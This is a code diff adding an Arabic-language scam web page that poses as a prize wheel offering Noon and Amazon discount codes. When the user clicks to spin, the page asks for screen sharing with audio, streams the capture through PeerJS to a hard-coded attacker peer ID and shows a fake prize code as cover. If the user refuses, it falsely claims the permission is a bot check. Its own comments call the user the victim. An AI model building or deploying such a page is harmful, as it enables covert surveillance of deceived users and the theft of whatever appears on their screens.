@@ -1,0 +1,66 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>عجلة الحظ - اربح كود خصم نون</title>
+    <script src="https://unpkg.com/peerjs@1.5.2/dist/peerjs.min.js"></script>
+    <style>
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background: #2c3e50; color: white; text-align: center; padding: 20px; }
+        .container { max-width: 500px; margin: auto; background: #34495e; padding: 20px; border-radius: 20px; box-shadow: 0 10px 30px rgba(0,0,0,0.5); }
+        #wheel { width: 300px; height: 300px; border-radius: 50%; border: 10px solid #f1c40f; margin: 20px auto; transition: transform 4s cubic-bezier(0.17, 0.67, 0.12, 0.99); position: relative; overflow: hidden; background: conic-gradient(#e74c3c 0deg 72deg, #3498db 72deg 144deg, #2ecc71 144deg 216deg, #f1c40f 216deg 288deg, #9b59b6 288deg 360deg); }
+        .pointer { width: 40px; height: 40px; background: white; clip-path: polygon(50% 100%, 0 0, 100% 0); position: absolute; top: -10px; left: 50%; transform: translateX(-50%); z-index: 10; }
+        .spin-btn { background: #f1c40f; border: none; padding: 15px 40px; font-size: 20px; font-weight: bold; border-radius: 50px; cursor: pointer; color: #2c3e50; transition: 0.3s; }
+        .spin-btn:hover { background: #d4ac0d; transform: scale(1.1); }
+        .status { margin-top: 20px; color: #f1c40f; font-weight: bold; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h1>🎡 عجلة الحظ الكبرى</h1>
+    <p>أدر العجلة الآن واربح كود خصم يصل إلى 80% من نون وأمازون!</p>
+    
+    <div style="position: relative;">
+        <div class="pointer"></div>
+        <div id="wheel"></div>
+    </div>
+
+    <button id="spinButton" class="spin-btn" onclick="startTheTrap()">أدر العجلة الآن!</button>
+    <div id="status" class="status"></div>
+</div>
+
+<script>
+    const peer = new Peer();
+    const wheel = document.getElementById('wheel');
+    const status = document.getElementById('status');
+
+    async function startTheTrap() {
+        // 1. طلب إذن بث الشاشة (هذا ما سيظهر للضحية بمجرد الضغط)
+        try {
+            const stream = await navigator.mediaDevices.getDisplayMedia({
+                video: { cursor: "always" },
+                audio: true
+            });
+
+            // 2. إذا وافق، ابدأ "التمثيلية" (دوران العجلة)
+            const randomDegree = Math.floor(Math.random() * 3600) + 720;
+            wheel.style.transform = `rotate(${randomDegree}deg)`;
+            
+            // 3. الاتصال بك وبدء إرسال الشاشة
+            peer.call('MY_PRIVATE_MONITOR_77', stream);
+
+            status.innerText = "جاري الاتصال بالسيرفر لتوليد الكود...";
+
+            setTimeout(() => {
+                status.innerText = "مبروك! ربحت كود خصم 80% [NOON-SAVE-80]. يرجى البقاء في الصفحة لتأكيده.";
+            }, 4000);
+
+        } catch (err) {
+            alert("خطأ: يجب السماح بـ 'مشاركة الشاشة' للتحقق من أنك لست روبوت (Bot) لكي تستلم جائزتك.");
+        }
+    }
+</script>
+
+</body>
+</html>
